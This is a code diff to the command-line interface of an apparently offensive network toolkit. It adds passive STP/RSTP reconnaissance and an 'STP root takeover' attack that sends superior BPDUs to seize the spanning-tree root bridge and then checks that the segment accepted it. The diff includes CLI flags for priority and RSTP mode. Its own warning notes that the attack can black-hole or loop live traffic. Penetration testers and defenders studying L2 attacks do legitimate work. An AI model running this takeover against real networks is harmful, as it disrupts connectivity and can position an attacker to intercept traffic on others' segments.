@@ -204,6 +204,88 @@ def run_lldp_scan(interface, timeout):
             print('        ttl           : {}s'.format(n['ttl']))
 
 
+def run_stp_scan(interface, timeout):
+    """Passive STP recon: observe the spanning tree and report the root bridge."""
+    from routopsy.protocols import stp
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Listening for STP/RSTP BPDUs on {} for {:.0f}s'.format(interface, timeout))
+    obs = stp.observe(interface, timeout=timeout)
+
+    if obs['root_priority'] is None:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No BPDUs heard. STP may be disabled on this port, it may be an '
+              'edge/portfast port, or BPDUs are filtered.')
+        return
+
+    root_mac = obs['root_mac']
+    print(Fore.GREEN + Style.BRIGHT + '\n[+]Current root bridge: {}'.format(
+        stp.format_bridge_id(obs['root_priority'], root_mac)))
+    print(Fore.GREEN + Style.BRIGHT + '[+]Saw {} BPDU(s) from {} bridge(s):'.format(
+        obs['bpdu_count'], len(obs['bridges'])))
+    for b in obs['bridges']:
+        print('    bridge {} (root path cost {}, {})'.format(
+            stp.format_bridge_id(b['bridge_priority'], b['bridge_mac']),
+            b['path_cost'],
+            'RSTP' if b['version'] >= stp.RSTP_VERSION else 'STP'))
+
+    our_mac = utility.get_mac_address_from_interface(interface)
+    if our_mac:
+        win = stp.is_superior(0, our_mac, obs['root_priority'], root_mac)
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]At priority 0 we ({}) {} win the root election.'.format(
+                  our_mac, 'WOULD' if win else 'would NOT'))
+
+
+def run_stp_takeover(interface, priority, duration, rstp=False):
+    """Flagship L2 attack: claim the STP root bridge, then verify acceptance."""
+    from routopsy.protocols import stp
+
+    our_mac = utility.get_mac_address_from_interface(interface)
+    if not our_mac:
+        print(Fore.RED + Style.BRIGHT +
+              '[!]Could not read a MAC for {} -- cannot form a Bridge ID.'.format(interface))
+        sys.exit(1)
+
+    print(Fore.RED + Style.BRIGHT +
+          '[!]STP ROOT TAKEOVER is disruptive: it reshapes the live L2 topology '
+          'and can black-hole or loop traffic. Only run this where you are '
+          'authorised to disrupt the segment, and keep out-of-band access.')
+
+    # Observe first so we can report the current root and predict the outcome.
+    obs = stp.observe(interface, timeout=min(duration, 8.0))
+    if obs['root_priority'] is not None:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Current root bridge: {}'.format(
+            stp.format_bridge_id(obs['root_priority'], obs['root_mac'])))
+        if not stp.is_superior(priority, our_mac, obs['root_priority'], obs['root_mac']):
+            print(Fore.YELLOW + Style.BRIGHT +
+                  '[-]Warning: our Bridge ID {} is NOT superior to the current root '
+                  '-- lower --stp-priority to win.'.format(
+                      stp.format_bridge_id(priority, our_mac)))
+    else:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No existing BPDUs heard; claiming root anyway.')
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Claiming root as {} for {:.0f}s ({} BPDU every 2s)...'.format(
+              stp.format_bridge_id(priority, our_mac), duration,
+              'RSTP' if rstp else '802.1D'))
+    sent = stp.claim_root(interface, our_mac, priority, duration, rstp=rstp)
+    print(Fore.GREEN + Style.BRIGHT + '[+]Sent {} superior BPDU(s).'.format(sent))
+
+    result = stp.verify_takeover(interface, priority, our_mac)
+    if result['status'] == 'confirmed':
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]Takeover CONFIRMED: the segment now cites {} as root.'.format(
+                  stp.format_bridge_id(priority, our_mac)))
+    elif result['status'] == 'likely':
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]Takeover LIKELY succeeded. {}'.format(result['note'] or ''))
+    else:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Takeover NOT confirmed. {}'.format(result['note'] or ''))
+
+
 def run_vxlan_inject(interface, target, vni_spec, overlay, port, reach_ip,
                      poison_mac, listen, timeout):
     """Self-contained VXLAN overlay injection + FDB poisoning.
@@ -743,6 +825,10 @@ def cli():
     parser.add_argument('--vxlan-local-ip', required=False, metavar='CIDR', help='Overlay IP to assign to the kernel VTEP for --vxlan-connect, e.g. 10.123.123.66/24.')
     parser.add_argument('--vxlan-disconnect', required=False, action='store_true', help='Tear down the kernel VTEP created by --vxlan-connect (uses --vxlan-vni to derive the interface name).')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
+    parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
+    parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
+    parser.add_argument('--stp-priority', required=False, type=int, metavar='N', help='Bridge priority to claim for --stp-takeover (0-65535, lower wins; default 0). Set it just below the observed root to be less aggressive.')
+    parser.add_argument('--stp-rstp', required=False, action='store_true', help='For --stp-takeover: emit RSTP (802.1w) BPDUs instead of the default classic 802.1D Configuration BPDUs. The classic default is processed by both kernel Linux bridges and RSTP switches; use this only if a target ignores legacy BPDUs.')
 
     args = parser.parse_args()
 
@@ -816,6 +902,29 @@ def cli():
             sys.exit(1)
         run_lldp_scan(args.interface,
                       float(args.scan_timeout) if args.scan_timeout else 35.0)
+        sys.exit(0)
+
+    # --stp-scan is passive L2 recon: observe the spanning tree. Handle+exit.
+    if args.stp_scan:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --stp-scan.')
+            sys.exit(1)
+        run_stp_scan(args.interface,
+                     float(args.scan_timeout) if args.scan_timeout else 10.0)
+        sys.exit(0)
+
+    # --stp-takeover is the flagship L2 attack: claim the root bridge. Handle+exit.
+    if args.stp_takeover:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --stp-takeover.')
+            sys.exit(1)
+        priority = args.stp_priority if args.stp_priority is not None else 0
+        if priority < 0 or priority > 0xFFFF:
+            print('--stp-priority must be 0-65535.')
+            sys.exit(1)
+        run_stp_takeover(args.interface, priority,
+                         float(args.scan_timeout) if args.scan_timeout else 30.0,
+                         bool(args.stp_rstp))
         sys.exit(0)
 
     # --crack is a self-contained mode: it does not need the scan/attack
